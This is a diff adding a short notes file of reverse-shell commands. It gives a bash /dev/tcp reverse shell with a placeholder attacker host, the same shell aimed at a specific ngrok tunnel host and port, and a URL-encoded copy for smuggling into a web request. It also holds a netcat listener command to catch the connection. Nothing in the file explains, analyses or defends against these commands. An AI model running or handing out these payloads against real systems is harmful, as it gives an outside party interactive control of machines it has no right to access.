@@ -1,0 +1,13 @@
+bash -c "bash -i >& /dev/tcp/attackerip/attackerport 0>&1"
+
+bash -c "bash -i >& /dev/tcp/0.tcp.in.ngrok.io/14416 0>&1"
+
+bash -c "bash -i >%26 %2fdev%2ftcp%2f0.tcp.in.ngrok.io%2f14416 0>%261"
+
+in terminal 
+
+sudo nc -lvp 53
+
+
+
+
